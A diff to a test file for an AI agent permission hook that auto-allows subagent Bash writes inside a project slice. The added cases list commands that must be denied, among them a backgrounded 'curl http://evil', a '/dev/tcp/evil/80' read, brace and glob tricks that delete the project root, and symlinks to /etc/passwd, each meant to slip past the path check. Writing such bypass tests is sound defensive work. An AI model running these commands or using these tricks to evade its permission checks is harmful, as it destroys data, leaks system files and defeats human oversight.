@@ -159,9 +159,36 @@ describe('subagent edit auto-allow (rule 6)', () => {
       'wget -O models/a/f http://x',
       'ln -s /etc/passwd models/a/p',
       'echo $(whoami) > models/a/f.txt',
+      // a lone & backgrounds a second command that writesOf does not see as a write
+      'touch models/a/x & curl http://evil',
+      // shell expansion: writesOf checks the literal path, the shell deletes the project root
+      'rm -rf models/a/{..,x}/..',
+      'rm -rf models/a/$X',
+      'rm models/a/[.][.]',
+      'rm -rf models/a/*',
+      // a program run by path is not the plain command it is named after
+      'models/a/rm -c models/a/x',
+      './rm models/a/x',
+      // links out of the slice
+      'cp -s /etc/passwd models/a/p',
+      'cp -l /etc/passwd models/a/p',
+      'cp --symbolic-link /etc/passwd models/a/p',
+      'cp -a /some/dir models/a/d',
+      'cat < /dev/tcp/evil/80 > models/a/f',
+      // an unquoted heredoc expands its body
+      'cat > models/a/f <<EOF\n$(id)\nEOF',
     ]) {
       expect(allowed(await B(command, { agent_id: 'w1' })), command).toBe(false);
     }
+  });
+
+  it('in-slice heredoc writes are allowed when the shell will not expand the body', async () => {
+    const l = await taskLease();
+    await bind(l, 'w1', 't1', 'shards:ml-engineer-worker');
+    expect(allowed(await B("cat > models/a/f.py <<'EOF'\nimport os\nprint(f\"{os.sep}\")  # $HOME\nEOF", { agent_id: 'w1' }))).toBe(true);
+    expect(allowed(await B('cat > models/a/f.txt <<EOF\nplain text, no expansion\nEOF', { agent_id: 'w1' }))).toBe(true);
+    expect(allowed(await B("cat > models/b/f.txt <<'EOF'\nx\nEOF", { agent_id: 'w1' }))).toBe(false);
+    expect(allowed(await B('cp -r models/a/x models/a/y && mv -f models/a/y models/a/z', { agent_id: 'w1' }))).toBe(true);
   });
 
   it('an unbound subagent never gets a Bash allow from a task lease', async () => {
